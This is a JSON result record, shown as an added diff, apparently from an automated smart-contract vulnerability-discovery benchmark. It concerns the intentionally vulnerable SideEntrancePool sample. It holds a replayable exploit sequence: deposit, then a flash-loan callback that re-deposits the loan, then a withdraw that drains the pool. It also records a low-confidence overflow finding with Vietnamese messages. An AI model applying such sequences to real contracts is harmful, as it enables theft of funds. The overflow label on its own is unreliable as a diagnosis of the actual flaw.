@@ -1,0 +1,170 @@
+{
+  "schema_version": 1,
+  "protocol_id": "rq3-heldout-v1",
+  "sample_id": "sideentrance/Vuln_SideEntrancePool.sol",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "G",
+  "seed": 2,
+  "budget_sequences": 3000,
+  "is_mock": false,
+  "status": "found",
+  "findings": [
+    {
+      "detector": "integer_overflow",
+      "rq1_class": "so_hoc",
+      "function": "deposit",
+      "line": 19,
+      "message": "phép add không kiểm tra tràn số (unchecked / unsafe_*)",
+      "confidence": "low",
+      "hints": {
+        "entrypoint": "deposit",
+        "target_var": "balances"
+      }
+    }
+  ],
+  "evidence": {
+    "oracle": "O1+O2",
+    "profit_usd": 2000.0,
+    "victim_loss_usd": 2000000.0,
+    "oracle_reproduced": true,
+    "ground_truth_validated": false,
+    "replay_validation_status": "oracle_only",
+    "target_functions": [
+      "deposit",
+      "flashLoan",
+      "withdraw"
+    ],
+    "actions": [
+      {
+        "k": "call",
+        "by": "agent",
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "deposit()"
+          }
+        },
+        "args": [],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "1000000000000000000"
+            }
+          ]
+        }
+      },
+      {
+        "k": "callback",
+        "call": {
+          "fn": {
+            "$fn": {
+              "contract": "target",
+              "signature": "flashLoan(uint256)"
+            }
+          },
+          "args": [
+            {
+              "$view": [
+                "target",
+                {
+                  "$bytes": "27e235e3"
+                },
+                "self"
+              ]
+            }
+          ],
+          "value": {
+            "$tuple": [
+              "c",
+              {
+                "$int": "0"
+              }
+            ]
+          }
+        },
+        "amount": {
+          "$view": [
+            "target",
+            {
+              "$bytes": "27e235e3"
+            },
+            "self"
+          ]
+        },
+        "queue": [
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "deposit()"
+              }
+            },
+            "args": [],
+            "value": {
+              "$tuple": [
+                "c",
+                {
+                  "$int": "1"
+                }
+              ]
+            }
+          },
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "deposit()"
+              }
+            },
+            "args": [],
+            "value": {
+              "$tuple": [
+                "loan"
+              ]
+            }
+          }
+        ]
+      },
+      {
+        "k": "call",
+        "by": "agent",
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "withdraw()"
+          }
+        },
+        "args": [],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      }
+    ],
+    "trace": [
+      "agent: target.deposit() value=1e18",
+      "agent gọi callback qua target.flashLoan(view:27e235e3(self)): [agent: target.deposit() value=1; agent: target.deposit() value=<số tiền vay>]",
+      "agent: target.withdraw()"
+    ],
+    "poc_path": "rq3/results_v1_sync/poc/sideentrance__Vuln_SideEntrancePool__G_seed2.json"
+  },
+  "cost": {
+    "setup_seconds": 0.3614,
+    "static_seconds": 0.0254,
+    "dynamic_seconds": 315.716,
+    "total_seconds": 316.1026,
+    "sequences_executed": 213,
+    "transactions_executed": 754
+  },
+  "error": null
+}
